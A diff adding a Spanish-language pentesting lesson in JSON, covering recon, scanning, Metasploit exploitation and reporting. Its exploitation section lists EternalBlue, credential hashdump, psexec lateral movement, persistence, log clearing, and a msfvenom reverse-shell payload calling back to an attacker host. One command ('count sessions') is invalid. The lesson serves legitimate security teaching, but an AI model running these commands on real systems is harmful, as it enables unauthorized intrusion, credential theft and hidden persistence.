@@ -1,0 +1,46 @@
+{
+  "id": "security-penetration-testing",
+  "title": "Pruebas de penetración",
+  "introduction": "Las pruebas de penetración simulan ataques reales para encontrar vulnerabilidades antes de que los hackers lo hagan. Aprende metodología, herramientas y técnicas de pentesting.",
+  "sections": [
+    {
+      "title": "Fase de reconocimiento",
+      "content": "Recolecta información sobre el objetivo sin interactuar directamente. Esta fase es pasiva y no detectable.",
+      "code": "#!/bin/bash\n# Reconocimiento pasivo\n\nOBJETIVO=$1\nRECON=\"/reconocimiento/$OBJETIVO\"\nmkdir -p \"$RECON\"\n\necho \"=== Reconocimiento Pasivo ===\"\n\n# 1. WHOIS\necho \"[1/5] Consultando WHOIS...\"\nwhois $OBJETIVO > \"$RECON/whois.txt\"\n\n# 2. DNS\necho \"[2/5] Enumerando registros DNS...\"\ndig $OBJETIVO ANY > \"$RECON/dig_any.txt\"\ndig $OBJETIVO MX > \"$RECON/dig_mx.txt\"\ndig $OBJETIVO NS > \"$RECON/dig_ns.txt\"\n\n# 3. Subdominios\necho \"[3/5] Buscando subdominios...\"\nsubfinder -d $OBJETIVO -o \"$RECON/subdominios.txt\"\n\n# 4. Google Dorking\necho \"[4/5] Buscando en motores de búsqueda...\"\necho \"site:$OBJETIVO filetype:pdf\" > \"$RECON/google_dorks.txt\"\necho \"site:$OBJETIVO inurl:admin\" >> \"$RECON/google_dorks.txt\"\necho \"site:$OBJETIVO intitle:\\\"index of\\\"\" >> \"$RECON/google_dorks.txt\"\n\n# 5. Shodan\necho \"[5/5] Consultando Shodan...\"\n# shodan search \"hostname:$OBJETIVO\" > \"$RECON/shodan.txt\"\n\necho \"Reconocimiento completado en: $RECON\"",
+      "codeLanguage": "bash"
+    },
+    {
+      "title": "Fase de escaneo y enumeración",
+      "content": "Identifica servicios, versiones y posibles puntos de entrada de forma activa.",
+      "code": "#!/bin/bash\n# Escaneo activo\n\nOBJETIVO=$1\nESCANEO=\"/escaneo/$OBJETIVO\"\nmkdir -p \"$ESCANEO\"\n\necho \"=== Escaneo Activo ===\"\n\n# 1. Descubrimiento de hosts\necho \"[1/4] Descubriendo hosts...\"\nnmap -sn $OBJETIVO/24 -oG \"$ESCANEO/hosts.txt\"\n\n# 2. Escaneo de puertos completo\necho \"[2/4] Escaneando puertos...\"\nnmap -p- -T4 --min-rate 1000 $OBJETIVO -oA \"$ESCANEO/puertos\"\n\n# 3. Detección de servicios\necho \"[3/4] Detectando servicios...\"\nPORTS=$(cat \"$ESCANEO/puertos.gnmap\" | grep \"Ports:\" | awk -F'Ports: ' '{print $2}' | awk -F',' '{print $1}' | awk -F'/' '{print $1}' | tr '\\n' ',')\nnmap -sV -sC -p $PORTS $OBJETIVO -oA \"$ESCANEO/servicios\"\n\n# 4. Enumeración\necho \"[4/4] Enumerando servicios...\"\n\n# SMB\nenum4linux -a $OBJETIVO > \"$ESCANEO/smb_enum.txt\" 2>/dev/null\n\n# SNMP\nsnmpwalk -v2c -c public $OBJETIVO > \"$ESCANEO/snmp_walk.txt\" 2>/dev/null\n\n# HTTP\nnikto -h $OBJETIVO > \"$ESCANEO/http_nikto.txt\" 2>/dev/null\n\necho \"Escaneo completado en: $ESCANEO\"",
+      "codeLanguage": "bash"
+    },
+    {
+      "title": "Explotación con Metasploit",
+      "content": "Usa Metasploit Framework para explotar vulnerabilidades encontradas de forma controlada.",
+      "code": "# Iniciar Metasploit Console\nmsfconsole\n\n# Buscar exploits\nsearch type:exploit platform:windows smb\nsearch type:exploit platform:linux ssh\n\n# Usar exploit\nuse exploit/windows/smb/ms17_010_eternalblue\nshow options\nset RHOSTS 192.168.1.100\nset LHOST 192.168.1.10\nexploit\n\n# Verificar sesión\ncount sessions\nsessions -i 1\n\n# Meterpreter - post explotación\nsysinfo\ngetuid\ngetsystem\nhashdump\n\n# Mover lateral\nuse exploit/windows/smb/psexec\nset RHOSTS 192.168.1.101\nset SMBUser admin\nset SMBPass password123\nexploit\n\n# Persistencia\nrun persistence -U -i 10 -p 4444 -r 192.168.1.10\n\n# Limpiar rastros\nclearlogs\n\n# Generar payload\nmsfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.1.10 LPORT=4444 -f exe -o payload.exe\n\n# Crear handler multi\ndb_connect\nuse exploit/multi/handler\nset payload windows/x64/meterpreter/reverse_tcp\nset LHOST 0.0.0.0\nset LPORT 4444\nexploit -j",
+      "codeLanguage": "bash"
+    },
+    {
+      "title": "Generación de reporte",
+      "content": "Documenta hallazgos, evidencias y recomendaciones en un reporte profesional.",
+      "code": "#!/bin/bash\n# Generador de reporte de pentest\n\nCASO=$1\nREPORTE=\"/reportes/pentest-$CASO.md\"\n\ncat > \"$REPORTE\" << 'EOF'\n# Reporte de Prueba de Penetración\n\n## Información del Proyecto\n- **Cliente:** [Nombre del Cliente]\n- **Fecha:** [Fecha]\n- **Alcance:** [Alcance definido]\n- **Metodología:** OWASP / PTES\n\n## Resumen Ejecutivo\n[Resumen no técnico de hallazgos principales]\n\n## Hallazgos Críticos\n### CVE-XXXX-XXXXX: [Nombre de Vulnerabilidad]\n- **Severidad:** Crítica (CVSS 9.8)\n- **Servicio affected:** [Servicio]\n- **Descripción:** [Descripción detallada]\n- **Evidencia:** [Screenshots/logs]\n- **Impacto:** [Impacto potencial]\n- **Remediación:** [Pasos para corregir]\n\n## Hallazgos Altos\n[Similar al anterior]\n\n## Hallazgos Medios\n[Similar al anterior]\n\n## Hallazgos Bajos\n[Similar al anterior]\n\n## Recomendaciones Generales\n1. [Recomendación 1]\n2. [Recomendación 2]\n3. [Recomendación 3]\n\n## Cronograma de Remediación\n| Severidad | Tiempo Máximo |\n|-----------|---------------|\n| Crítica    | 24 horas       |\n| Alta       | 7 días         |\n| Media      | 30 días        |\n| Baja       | 90 días        |\n\n## Anexos\n- Evidencia técnica\n- Herramientas utilizadas\n- Logs de ejecución\nEOF\n\necho \"Reporte generado en: $REPORTE\"\necho \"Recuerda personalizar el reporte con los hallazgos reales\"",
+      "codeLanguage": "bash"
+    }
+  ],
+  "conclusion": "Las pruebas de penetración siguen una metodología estructurada: reconocimiento, escaneo, explotación y reporte. Usa herramientas como Nmap, Metasploit y OWASP ZAP. Siempre obtén autorización antes de pentest.",
+  "faq": [
+    {
+      "question": "¿Necesito autorización para hacer pentesting?",
+      "answer": "Sí, absolutamente. Siempre obtén autorización por escrito del propietario del sistema. Sin autorización, es ilegal."
+    },
+    {
+      "question": "¿Cuánto dura un pentest típico?",
+      "answer": "Depende del alcance: 1-2 semanas para una aplicación web, 4-6 semanas para infraestructura completa. Incluye planificación y reporte."
+    },
+    {
+      "question": "¿Pentest o escaneo de vulnerabilidades?",
+      "answer": "El escaneo automático encuentra vulnerabilidades conocidas. El pentest busca vulnerabilidades desconocidas y prueba explotación real. Son complementarios."
+    }
+  ]
+}
